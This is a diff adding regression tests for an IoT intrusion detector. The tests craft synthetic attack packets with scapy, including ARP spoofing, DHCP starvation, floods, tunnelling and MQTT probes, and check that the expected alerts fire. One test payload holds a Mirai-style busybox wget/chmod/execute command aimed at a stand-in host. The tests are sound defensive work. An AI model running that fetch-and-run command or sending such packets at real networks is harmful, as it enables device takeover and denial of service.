@@ -1,0 +1,421 @@
+"""
+Regression tests of the IoT signatures: every scenario builds a small synthetic PCAP
+(attack + background), replays it through the detectors and checks the expected alert.
+A separate benign capture checks that normal IoT traffic raises nothing.
+
+    python3 -m unittest tests.test_iot_detectors -v
+"""
+import asyncio
+import os
+import random
+import string
+import tempfile
+import unittest
+
+from scapy.all import (ARP, BOOTP, DHCP, DNS, DNSQR, DNSRR, ICMP, IP, TCP, UDP, Ether, GRE, Raw,
+                       wrpcap)
+
+from scapy.layers.llmnr import LLMNRResponse
+
+from tests.replay_pcap import replay
+from _NetTrafic.MySnifferClass import MySniffer
+
+def MySnifferExtract(packet):
+    return MySniffer.extract_features(packet)
+
+IOT_DEV = "192.168.30.50"        # legitimate IoT device
+ATTACKER = "192.168.30.66"       # compromised device in the IoT VLAN
+ATT_MAC = "de:ad:be:ef:00:66"
+IOT_MAC = "00:11:22:33:44:50"
+GW = "192.168.30.1"
+GW_MAC = "00:00:0c:00:00:01"
+OFFICE = "192.168.20.10"
+EXTERNAL = "198.51.100.10"
+
+
+def eth(src_mac=ATT_MAC, dst_mac=GW_MAC):
+    return Ether(src=src_mac, dst=dst_mac)
+
+
+def stamp(packets, start=1_700_000_000.0, step=0.001):
+    for i, p in enumerate(packets):
+        if not getattr(p, "_fixed_time", False):
+            p.time = start + i * step
+    return packets
+
+
+def background(n=50):
+    """Normal IoT telemetry - mixed into every attack capture"""
+    pkts = []
+    for i in range(n):
+        pkts.append(eth(IOT_MAC) / IP(src=IOT_DEV, dst=GW, ttl=64) /
+                    TCP(sport=40000 + i % 5, dport=1883, flags="PA") / Raw(b"\x30\x10\x00\x04temp21.5C"))
+    return pkts
+
+
+def run(packets):
+    with tempfile.TemporaryDirectory() as tmp:
+        path = os.path.join(tmp, "scenario.pcap")
+        wrpcap(path, packets)
+        alerts, _ = asyncio.run(replay([path], verbose=False))
+    return alerts
+
+
+class TestIotSignatures(unittest.TestCase):
+
+    def assertAlert(self, packets, alert_type, attacker=ATTACKER):
+        alerts = run(stamp(background() + packets))
+        types = {a["type"] for a in alerts}
+        self.assertIn(alert_type, types, f"got {types}")
+        if attacker is not None:
+            hits = [a for a in alerts if a["type"] == alert_type]
+            self.assertIn(attacker, {a["src_ip"] for a in hits})
+        return alerts
+
+    # ---------------- Block 1: L2 / access ----------------
+    def test_arp_spoof(self):
+        pkts = [eth(IOT_MAC) / ARP(op=2, psrc=GW, hwsrc=GW_MAC, pdst=IOT_DEV),
+                eth(ATT_MAC) / ARP(op=2, psrc=GW, hwsrc=ATT_MAC, pdst=IOT_DEV)]
+        self.assertAlert(pkts, "ARP_SPOOFING_DETECTED", attacker=None)
+
+    def test_arp_sweep(self):
+        pkts = [eth(ATT_MAC, "ff:ff:ff:ff:ff:ff") / ARP(op=1, psrc=ATTACKER, hwsrc=ATT_MAC, pdst=f"192.168.30.{i}")
+                for i in range(1, 60)]
+        self.assertAlert(pkts, "ARP_SWEEP")
+
+    def test_dhcp_starvation(self):
+        pkts = []
+        for i in range(40):
+            mac = "02:00:00:%02x:%02x:%02x" % (i, i, i)
+            pkts.append(Ether(src=mac, dst="ff:ff:ff:ff:ff:ff") / IP(src="0.0.0.0", dst="255.255.255.255") /
+                        UDP(sport=68, dport=67) / BOOTP(chaddr=bytes.fromhex(mac.replace(":", ""))) /
+                        DHCP(options=[("message-type", "discover"), "end"]))
+        self.assertAlert(pkts, "DHCP_STARVATION", attacker=None)
+
+    def test_rogue_dhcp(self):
+        def offer(server, mac):
+            return Ether(src=mac) / IP(src=server, dst="255.255.255.255") / UDP(sport=67, dport=68) / \
+                BOOTP(op=2, chaddr=b"\x00\x11\x22\x33\x44\x50") / \
+                DHCP(options=[("message-type", "offer"), ("server_id", server), "end"])
+        self.assertAlert([offer(GW, GW_MAC), offer(ATTACKER, ATT_MAC)], "ROGUE_DHCP_SERVER")
+
+    def test_mac_flood(self):
+        pkts = [Ether(src="02:%02x:%02x:00:00:01" % (i // 256, i % 256), dst="ff:ff:ff:ff:ff:ff") /
+                IP(src="10.0.0.1", dst="10.0.0.2") / UDP() for i in range(260)]
+        self.assertAlert(pkts, "MAC_FLOOD_CAM_OVERFLOW", attacker=None)
+
+    def test_shadow_mac_ttl(self):
+        pkts = [eth(IOT_MAC) / IP(src=IOT_DEV, dst=GW, ttl=64) / TCP(dport=80, flags="S")] + \
+               [eth(IOT_MAC) / IP(src=IOT_DEV, dst=GW, ttl=128) / TCP(dport=80, flags="S") for _ in range(3)]
+        self.assertAlert(pkts, "DEVICE_FINGERPRINT_CHANGE", attacker=IOT_DEV)
+
+    def test_responder_poisoning(self):
+        pkts = [eth() / IP(src=ATTACKER, dst=f"192.168.30.{10+i}") / UDP(sport=5355, dport=50000) /
+                LLMNRResponse(qd=DNSQR(qname=f"host{i}"), an=DNSRR(rrname=f"host{i}", rdata=ATTACKER))
+                for i in range(5)]
+        self.assertAlert(pkts, "NAME_RESOLUTION_POISONING")
+
+    # ---------------- Block 2: reconnaissance / brute force ----------------
+    def test_syn_scan(self):
+        pkts = [eth() / IP(src=ATTACKER, dst=IOT_DEV) / TCP(sport=55555, dport=p, flags="S") for p in range(1, 100)]
+        self.assertAlert(pkts, "TCP_PORT_SCAN")
+
+    def test_udp_scan(self):
+        pkts = [eth() / IP(src=ATTACKER, dst=IOT_DEV) / UDP(sport=55555, dport=p) for p in range(100, 160)]
+        self.assertAlert(pkts, "UDP_PORT_SCAN")
+
+    def test_stealth_scans(self):
+        for flags, alert in (("FPU", "TCP_XMAS_SCAN"), ("", "TCP_NULL_SCAN"), ("F", "TCP_FIN_SCAN")):
+            with self.subTest(alert):
+                pkts = [eth() / IP(src=ATTACKER, dst=IOT_DEV) / TCP(dport=22, flags=flags)]
+                self.assertAlert(pkts, alert)
+
+    def test_mirai_scan(self):
+        pkts = []
+        for i in range(1, 5):
+            dst = f"192.168.30.{100 + i}"
+            seq = int.from_bytes(bytes(map(int, dst.split("."))), "big")
+            pkts.append(eth() / IP(src=ATTACKER, dst=dst) / TCP(dport=23, flags="S", seq=seq))
+        self.assertAlert(pkts, "MIRAI_SCAN_FINGERPRINT")
+
+    def test_brute_telnet_from_iot_vlan(self):
+        # The bug fixed in this version: traffic from a local VLAN was ignored
+        pkts = [eth() / IP(src=ATTACKER, dst=IOT_DEV) / TCP(sport=41000 + i, dport=23, flags="S") for i in range(15)]
+        self.assertAlert(pkts, "TELNET_BRUTE_FORCE")
+
+    def test_brute_ssh(self):
+        pkts = [eth() / IP(src=ATTACKER, dst=IOT_DEV) / TCP(sport=42000 + i, dport=22, flags="S") for i in range(15)]
+        self.assertAlert(pkts, "SSH_BRUTE_FORCE")
+
+    def test_lateral_movement(self):
+        pkts = [eth() / IP(src=ATTACKER, dst=OFFICE) / TCP(dport=445, flags="S")]
+        self.assertAlert(pkts, "IOT_LATERAL_MOVEMENT")
+
+    # ---------------- Block 3: C2 / exfiltration / post-exploitation ----------------
+    def test_icmp_tunnel(self):
+        payload = os.urandom(400)
+        pkts = [eth() / IP(src=ATTACKER, dst=EXTERNAL) / ICMP() / Raw(payload)]
+        self.assertAlert(pkts, "ICMP_TUNNELING_SUSPECTED")
+
+    def test_dns_tunnel(self):
+        rnd = random.Random(1)
+        pkts = []
+        for _ in range(20):
+            label = "".join(rnd.choice(string.ascii_lowercase + string.digits) for _ in range(50))
+            pkts.append(eth() / IP(src=ATTACKER, dst=GW) / UDP(sport=53000, dport=53) /
+                        DNS(rd=1, qd=DNSQR(qname=f"{label}.tunnel.twojadomena.lab", qtype="NULL")))
+        self.assertAlert(pkts, "DNS_TUNNELING_SUSPECTED")
+
+    def test_dns_water_torture(self):
+        rnd = random.Random(2)
+        pkts = []
+        for _ in range(80):
+            sub = "".join(rnd.choice(string.ascii_lowercase) for _ in range(12))
+            pkts.append(eth() / IP(src=ATTACKER, dst=GW) / UDP(sport=53001, dport=53) /
+                        DNS(rd=1, qd=DNSQR(qname=f"{sub}.victim.lab")))
+        self.assertAlert(pkts, "DNS_WATER_TORTURE")
+
+    def test_beacon(self):
+        pkts = []
+        for i in range(12):
+            p = eth() / IP(src=ATTACKER, dst=EXTERNAL) / TCP(sport=50000 + i, dport=8080, flags="S")
+            p.time = 1_700_000_000.0 + i * 5.0 + random.Random(i).uniform(-0.1, 0.1)
+            p._fixed_time = True
+            pkts.append(p)
+        self.assertAlert(pkts, "C2_BEACONING")
+
+    def test_exfil_burst(self):
+        pkts = [eth() / IP(src=ATTACKER, dst=EXTERNAL) / TCP(sport=50500, dport=4444, flags="PA") / Raw(os.urandom(1400))
+                for _ in range(4000)]
+        self.assertAlert(pkts, "DATA_EXFILTRATION_BURST")
+
+    def test_mirai_loader_telnet(self):
+        cmd = b"cd /tmp; /bin/busybox wget http://198.51.100.10/bins/mirai.arm7; chmod 777 mirai.arm7; ./mirai.arm7\r\n"
+        pkts = [eth() / IP(src=EXTERNAL, dst=IOT_DEV) / TCP(sport=51000, dport=23, flags="PA") / Raw(cmd)]
+        self.assertAlert(pkts, "IOT_MALWARE_LOADER", attacker=EXTERNAL)
+
+    def test_mirai_loader_http(self):
+        req = b"GET /bins/mirai.mips HTTP/1.1\r\nHost: 198.51.100.10\r\n\r\n"
+        pkts = [eth() / IP(src=IOT_DEV, dst=EXTERNAL) / TCP(sport=51001, dport=80, flags="PA") / Raw(req)]
+        self.assertAlert(pkts, "IOT_MALWARE_LOADER", attacker=IOT_DEV)
+
+    # ---------------- Block 4: DoS ----------------
+    def test_syn_flood(self):
+        pkts = [eth() / IP(src=ATTACKER, dst=IOT_DEV) / TCP(sport=1024 + i % 60000, dport=80, flags="S") for i in range(1100)]
+        self.assertAlert(pkts, "SYN_FLOOD_FROM_SOURCE")
+
+    def test_spoofed_syn_flood(self):
+        rnd = random.Random(3)
+        pkts = [eth() / IP(src=f"10.{rnd.randint(0,255)}.{rnd.randint(0,255)}.{rnd.randint(1,254)}", dst=IOT_DEV) /
+                TCP(sport=1024 + i, dport=80, flags="S") for i in range(1100)]
+        self.assertAlert(pkts, "SYN_FLOOD_SPOOFED", attacker=None)
+
+    def test_udp_flood(self):
+        pkts = [eth() / IP(src=ATTACKER, dst=IOT_DEV) / UDP(sport=40000, dport=53) / Raw(b"A" * 100) for _ in range(1100)]
+        self.assertAlert(pkts, "UDP_FLOOD_FROM_SOURCE")
+
+    def test_icmp_flood(self):
+        pkts = [eth() / IP(src=ATTACKER, dst=IOT_DEV) / ICMP() for _ in range(1100)]
+        self.assertAlert(pkts, "ICMP_FLOOD_FROM_SOURCE")
+
+    def test_http_flood(self):
+        req = b"GET / HTTP/1.1\r\nHost: cam\r\n\r\n"
+        pkts = [eth() / IP(src=ATTACKER, dst=IOT_DEV) / TCP(sport=30000 + i, dport=80, flags="PA") / Raw(req) for i in range(250)]
+        self.assertAlert(pkts, "HTTP_FLOOD")
+
+    def test_ttl1_flood(self):
+        pkts = [eth() / IP(src=ATTACKER, dst=EXTERNAL, ttl=1) / TCP(dport=80, flags="S") for _ in range(250)]
+        self.assertAlert(pkts, "TTL_EXPIRY_FLOOD")
+
+    def test_overlapping_fragments(self):
+        pkts = [eth() / IP(src=ATTACKER, dst=IOT_DEV, id=777, flags="MF", frag=0, proto=17) / Raw(b"A" * 24),
+                eth() / IP(src=ATTACKER, dst=IOT_DEV, id=777, frag=1, proto=17) / Raw(b"B" * 24)]
+        self.assertAlert(pkts, "IP_FRAGMENT_OVERLAP")
+
+    def test_ip_in_ip(self):
+        pkts = [eth() / IP(src=ATTACKER, dst=IOT_DEV) / IP(src="10.9.9.9", dst=IOT_DEV) / ICMP()]
+        self.assertAlert(pkts, "IP_IN_IP_TUNNEL")
+
+    def test_gre(self):
+        pkts = [eth() / IP(src=ATTACKER, dst=EXTERNAL) / GRE() / IP(dst="10.1.1.1") / UDP() for _ in range(3)]
+        self.assertAlert(pkts, "GRE_TUNNEL")
+
+    # ---------------- Block 4b: volumetric / aggregate DoS ----------------
+    # Aggregate windows are closed by the first packet of the next window, so every
+    # scenario ends with one ordinary packet a few seconds after the attack.
+    T0 = 1_700_000_000.0
+
+    @staticmethod
+    def at(packet, t):
+        packet.time = t
+        packet._fixed_time = True
+        return packet
+
+    def closing_packet(self, t):
+        return self.at(eth(IOT_MAC) / IP(src=IOT_DEV, dst=GW) / UDP(sport=40001, dport=9999), t)
+
+    def botnet_syn(self, n, start, step=0.001):
+        rnd = random.Random(5)
+        return [self.at(eth() / IP(src=f"10.{rnd.randint(0,255)}.{rnd.randint(0,255)}.{rnd.randint(1,254)}",
+                                   dst=IOT_DEV) / TCP(sport=1024 + i, dport=80, flags="S"), start + i * step)
+                for i in range(n)]
+
+    def test_volumetric_spike(self):
+        # 200 s of normal traffic at 10 pps, then 3 s at 1000 pps (> 20x the baseline)
+        pkts = [self.at(eth(IOT_MAC) / IP(src=IOT_DEV, dst=GW) / UDP(sport=40000, dport=9999),
+                        self.T0 + 1 + i * 0.1) for i in range(2000)]
+        pkts += [self.at(eth() / IP(src=f"10.0.{i % 200}.{1 + i // 200}", dst=IOT_DEV) / UDP(sport=40000, dport=80),
+                         self.T0 + 201 + i * 0.001) for i in range(3000)]
+        pkts.append(self.closing_packet(self.T0 + 210))
+        self.assertAlert(pkts, "VOLUMETRIC_DDOS_DETECTED", attacker=None)
+
+    def test_syn_flood_asymmetry(self):
+        # 600 SYNs nobody answers within one 5 s window
+        pkts = self.botnet_syn(600, self.T0 + 1) + [self.closing_packet(self.T0 + 10)]
+        self.assertAlert(pkts, "SYN_FLOOD_DETECTED", attacker=None)
+
+    def test_syn_flood_high_volume(self):
+        # 600 SYNs, but the server answers each one (normal SYN/ACK ratio)
+        pkts = self.botnet_syn(600, self.T0 + 1)
+        pkts += [self.at(eth(IOT_MAC) / IP(src=IOT_DEV, dst="10.0.0.1") / TCP(sport=80, dport=1024 + i, flags="A"),
+                         self.T0 + 1.0005 + i * 0.001) for i in range(600)]
+        pkts.append(self.closing_packet(self.T0 + 10))
+        self.assertAlert(pkts, "SYN_FLOOD_HIGH_VOLUME", attacker=None)
+
+    def test_distributed_ddos_below_per_source_thresholds(self):
+        # Botnet: every source sends a single packet - invisible to the per-source flood
+        # detector, visible only as source dispersion of the whole traffic
+        pkts = self.botnet_syn(600, self.T0 + 1) + [self.closing_packet(self.T0 + 10)]
+        alerts = self.assertAlert(pkts, "DISTRIBUTED_DENIAL_OF_SERVICE", attacker=None)
+        self.assertNotIn("SYN_FLOOD_FROM_SOURCE", {a["type"] for a in alerts})
+
+    # ---------------- Block 5: IoT L7 ----------------
+    def test_mqtt_wildcard(self):
+        subscribe = b"\x82\x06\x00\x01\x00\x01#\x00"
+        pkts = [eth() / IP(src=ATTACKER, dst=IOT_DEV) / TCP(sport=45000, dport=1883, flags="PA") / Raw(subscribe)]
+        self.assertAlert(pkts, "MQTT_WILDCARD_SUBSCRIBE")
+
+    def test_mqtt_anonymous(self):
+        connect = b"\x10\x12\x00\x04MQTT\x04\x02\x00\x3c\x00\x06client"
+        pkts = [eth() / IP(src=ATTACKER, dst=IOT_DEV) / TCP(sport=45001, dport=1883, flags="PA") / Raw(connect)]
+        self.assertAlert(pkts, "MQTT_ANONYMOUS_CONNECT")
+
+    def test_modbus_discovery(self):
+        req = b"\x00\x01\x00\x00\x00\x05\x00\x2b\x0e\x01\x00"
+        pkts = [eth() / IP(src=ATTACKER, dst=IOT_DEV) / TCP(sport=45002, dport=502, flags="PA") / Raw(req)]
+        self.assertAlert(pkts, "MODBUS_DEVICE_DISCOVERY")
+
+    def test_rtsp_probe(self):
+        req = b"OPTIONS rtsp://192.168.30.50/ RTSP/1.0\r\nCSeq: 1\r\n\r\n"
+        pkts = [eth("00:00:0c:00:00:02") / IP(src=OFFICE, dst=IOT_DEV) / TCP(sport=45003, dport=554, flags="PA") / Raw(req)]
+        self.assertAlert(pkts, "RTSP_CAMERA_PROBE", attacker=OFFICE)
+
+    def test_ssdp_amplification(self):
+        msearch = b'M-SEARCH * HTTP/1.1\r\nHOST: 239.255.255.250:1900\r\nMAN: "ssdp:discover"\r\nST: ssdp:all\r\nMX: 1\r\n\r\n'
+        pkts = [eth() / IP(src=ATTACKER, dst=IOT_DEV) / UDP(sport=1900, dport=1900) / Raw(msearch) for _ in range(60)]
+        self.assertAlert(pkts, "SSDP_AMPLIFICATION_ABUSE")
+
+    def test_coap_amplification(self):
+        get = b"\x40\x01\x12\x34\xbb.well-known\x04core"
+        pkts = [eth() / IP(src=ATTACKER, dst=IOT_DEV) / UDP(sport=40001, dport=5683) / Raw(get) for _ in range(60)]
+        self.assertAlert(pkts, "COAP_AMPLIFICATION_ABUSE")
+
+    # ---------------- Scanner allowlist (the NTA's own discovery) ----------------
+    def test_scanner_arp_sweep_suppressed_but_spoof_still_detected(self):
+        from _NetTrafic.iotDetectors import ArpDetector, NetworkMap
+        from scapy.all import ARP
+        net = NetworkMap()
+        net.scanner_macs.add(ATT_MAC.lower())      # pretend ATTACKER is the NTA's scanner
+        det = ArpDetector(net)
+        # 60 ARP requests from the scanner -> no ARP_SWEEP
+        alerts = []
+        for i in range(1, 60):
+            pkt = MySnifferExtract(eth(ATT_MAC, "ff:ff:ff:ff:ff:ff") /
+                                   ARP(op=1, psrc=ATTACKER, hwsrc=ATT_MAC, pdst=f"192.168.30.{i}"))
+            pkt["packet_time"] = 1_700_000_000.0 + i * 0.01
+            alerts += det.process(pkt)
+        self.assertNotIn("ARP_SWEEP", {a["type"] for a in alerts})
+        # but an ARP spoof (op=2, changing MAC) from the same IP is STILL caught
+        spoof = []
+        for mac in (GW_MAC, ATT_MAC):
+            pkt = MySnifferExtract(eth(mac) / ARP(op=2, psrc=GW, hwsrc=mac, pdst=IOT_DEV))
+            pkt["packet_time"] = 1_700_000_100.0
+            spoof += det.process(pkt)
+        self.assertIn("ARP_SPOOFING_DETECTED", {a["type"] for a in spoof})
+
+    def test_impersonation_mac_clone_with_foreign_ip(self):
+        from _NetTrafic.iotDetectors import IdsImpersonationDetector, NetworkMap
+        net = NetworkMap()
+        net.identities.add(("192.168.30.2", ATT_MAC.lower()))   # pretend this pair is the NTA
+        net.ids_ips.add("192.168.30.2"); net.ids_macs.add(ATT_MAC.lower())
+        det = IdsImpersonationDetector(net)
+        # attacker uses the NTA MAC but its own IP -> impersonation
+        pkt = MySnifferExtract(eth(ATT_MAC) / IP(src="192.168.30.199", dst=IOT_DEV) / TCP(dport=23, flags="S"))
+        pkt["packet_time"] = 1_700_000_000.0
+        self.assertIn("IDS_IMPERSONATION", {a["type"] for a in det.process(pkt)})
+
+    def test_impersonation_suppressed_sweep_still_flags_clone(self):
+        # Even though the cloned MAC is on the scanner allowlist (sweep suppressed),
+        # the impersonation detector still raises an alert for the clone.
+        from _NetTrafic.iotDetectors import IdsImpersonationDetector, NetworkMap
+        from scapy.all import ARP
+        net = NetworkMap()
+        net.identities.add(("192.168.30.2", ATT_MAC.lower()))
+        net.ids_ips.add("192.168.30.2"); net.ids_macs.add(ATT_MAC.lower())
+        net.scanner_macs.add(ATT_MAC.lower())
+        imp = IdsImpersonationDetector(net)
+        got = set()
+        for i in range(1, 60):
+            pkt = MySnifferExtract(eth(ATT_MAC, "ff:ff:ff:ff:ff:ff") /
+                                   ARP(op=1, psrc="192.168.30.199", hwsrc=ATT_MAC, pdst=f"192.168.30.{i}"))
+            pkt["packet_time"] = 1_700_000_000.0 + i * 0.01
+            got |= {a["type"] for a in imp.process(pkt)}
+        self.assertIn("IDS_IMPERSONATION", got)
+
+    def test_real_ids_not_flagged(self):
+        from _NetTrafic.iotDetectors import IdsImpersonationDetector, NetworkMap
+        net = NetworkMap()
+        net.identities.add(("192.168.30.2", ATT_MAC.lower()))
+        net.ids_ips.add("192.168.30.2"); net.ids_macs.add(ATT_MAC.lower())
+        det = IdsImpersonationDetector(net)
+        pkt = MySnifferExtract(eth(ATT_MAC) / IP(src="192.168.30.2", dst=IOT_DEV) / TCP(dport=23, flags="S"))
+        pkt["packet_time"] = 1_700_000_000.0
+        self.assertEqual([], det.process(pkt))
+
+    def test_scanner_port_scan_suppressed(self):
+        from _NetTrafic.iotDetectors import PortScanDetector, NetworkMap
+        net = NetworkMap()
+        net.scanner_ips.add(ATTACKER)
+        det = PortScanDetector(net)
+        alerts = []
+        for p in range(1, 100):
+            pkt = MySnifferExtract(eth() / IP(src=ATTACKER, dst=IOT_DEV) / TCP(sport=55555, dport=p, flags="S"))
+            pkt["packet_time"] = 1_700_000_000.0 + p * 0.01
+            alerts += det.process(pkt)
+        self.assertEqual([], alerts)
+
+    # ---------------- No false positives on normal traffic ----------------
+    def test_benign_traffic_is_quiet(self):
+        rnd = random.Random(4)
+        pkts = background(300)
+        pkts += [eth(IOT_MAC) / IP(src=IOT_DEV, dst=GW) / UDP(sport=5000 + i, dport=53) /
+                 DNS(rd=1, qd=DNSQR(qname=name)) for i, name in
+                 enumerate(["pool.ntp.org", "api.vendor-cloud.com", "time.google.com", "mqtt.vendor-cloud.com"] * 5)]
+        pkts += [eth(IOT_MAC) / IP(src=IOT_DEV, dst=EXTERNAL) / TCP(sport=46000 + i, dport=443, flags="S")
+                 for i in range(3)]
+        pkts += [eth("00:00:0c:00:00:10") / IP(src="192.168.10.5", dst=IOT_DEV) / TCP(sport=47000 + i, dport=22, flags="S")
+                 for i in range(5)]                      # admin from MGMT logs in a few times
+        pkts += [eth(IOT_MAC, "ff:ff:ff:ff:ff:ff") / ARP(op=1, psrc=IOT_DEV, hwsrc=IOT_MAC, pdst=GW) for _ in range(5)]
+        pkts += [eth(IOT_MAC) / IP(src=IOT_DEV, dst=GW) / ICMP() / Raw(b"abcdefghijklmnopqrstuvwabcdefghi") for _ in range(10)]
+        # Linux host: TTL 64 for unicast, but mDNS (RFC 6762) and other multicast use TTL 255
+        pkts += [eth(IOT_MAC) / IP(src=IOT_DEV, dst="224.0.0.251", ttl=255) / UDP(sport=5353, dport=5353) /
+                 DNS(qd=DNSQR(qname="_services._dns-sd._udp.local")) for _ in range(5)]
+        pkts += [eth(IOT_MAC) / IP(src=IOT_DEV, dst="192.168.30.255", ttl=255) / UDP(sport=40000, dport=9999)
+                 for _ in range(5)]
+        rnd.shuffle(pkts)
+        alerts = run(stamp(pkts, step=0.05))
+        self.assertEqual([], [(a["type"], a["src_ip"]) for a in alerts])
+
+
+if __name__ == "__main__":
+    unittest.main()
